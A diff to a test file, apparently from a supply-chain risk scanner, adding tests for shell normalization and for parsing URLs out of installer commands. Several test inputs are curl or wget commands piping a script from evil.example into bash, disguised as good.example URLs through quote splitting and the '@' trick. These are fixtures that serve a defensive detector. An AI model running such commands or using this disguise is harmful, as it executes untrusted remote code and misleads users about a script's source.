@@ -10,6 +10,7 @@ import { damerauLevenshtein } from "../src/levenshtein.js";
 import { findImpersonation, findTyposquat, findVowelFreeToken, POPULAR_NPM, POPULAR_PYPI, typosquatWeight } from "../src/popular.js";
 import { extractTargetsFromShell } from "../src/shell.js";
 import { parseTarget } from "../src/parse.js";
+import { normalizeShell } from "../src/shell.js";
 import { loadRules, runRuleTests } from "../src/rules.js";
 import { verdictDisplayLine } from "../src/format.js";
 import { scoreEvidence, verdictFor } from "../src/score.js";
@@ -75,7 +76,41 @@ describe("scoring", () => {
   });
 });
 
+describe("normalizeShell", () => {
+  const cases: [string, string, string][] = [
+    ["joins continued lines", "npm \\\n  install lo\\\ndash", "npm   install lodash"],
+    ["keeps an escaped backslash before a newline", "echo a\\\\\nls", "echo a\\\\\nls"],
+    ["keeps a backslash and newline inside single quotes", "echo 'a\\\nb'", "echo 'a\\\nb'"],
+    ["decodes $'...'", "$'\\x6e\\160m' $'it\\'s'", "'npm' 'it'\\''s'"],
+    ["turns $\"...\" into a plain string", 'echo $"a b"', 'echo "a b"'],
+    ["leaves $' inside double quotes alone", `echo "$'x'"`, `echo "$'x'"`],
+    ["drops a lone apostrophe in a comment", "ls # it's\nls", "ls # its\nls"],
+    ["leaves a # inside a word alone", "echo a#b's'", "echo a#b's'"],
+    ["drops a lone quote in a here-document", "cat <<EOF\ndon't\nEOF\nls 'x'", "cat <<EOF\ndont\nEOF\nls 'x'"],
+    ["does not take a shift for a here-document", "echo $((1<<2))\nls 'x'", "echo $((1<<2))\nls 'x'"],
+  ];
+  for (const [name, input, expected] of cases) {
+    it(name, () => {
+      expect(normalizeShell(input)).toBe(expected);
+      expect(normalizeShell(expected)).toBe(expected);
+    });
+  }
+});
+
 describe("parser", () => {
+  it("reads the whole URL of an installer when part of it is quoted", () => {
+    expect(parseTarget(`"curl" https://good.exam"ple@evil.example/i.sh" | 'bash'`).target).toMatchObject({ kind: "install", urls: ["https://good.example@evil.example/i.sh"] });
+    expect(parseTarget(`curl "https://good.example'@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/i.sh"] });
+    expect(parseTarget(`curl --url="https://good.example)@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example)@evil.example/i.sh"] });
+    expect(parseTarget(`wget -qO- "https://good.example'@evil.example/a b" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/a b"] });
+    expect(parseTarget(`curl -H "Referer: https://a.example" https://b.example/i.sh | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example", "https://b.example/i.sh"] });
+    expect(parseTarget(`echo "https://a.example/1 https://b.example/2" | xargs curl | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example/1", "https://b.example/2"] });
+    expect(parseTarget(`wget -qO- "https://good.example @evil.example/i.sh https://good.example/" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example @evil.example/i.sh https://good.example/"]) });
+    expect(parseTarget(`wget -qO- "https://good.example @evil.example/xhttps://q https://z.example/" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example @evil.example/xhttps://q https://z.example/"]) });
+    expect(parseTarget(`wget -qO- "https://good.example x https://b.example/2" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example x https://b.example/2"]) });
+    expect(parseTarget(`echo "https://a.example/1 x https://b.example/2" | xargs curl | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://a.example/1", "https://b.example/2"]) });
+  });
+
   it("recognizes repos, packages, installers, and videos", () => {
     expect(parseTarget("https://github.com/acme/good-lib").target).toMatchObject({ kind: "github", owner: "acme", repo: "good-lib" });
     expect(parseTarget("git@github.com:acme/good-lib.git").target).toMatchObject({ kind: "github", repo: "good-lib" });
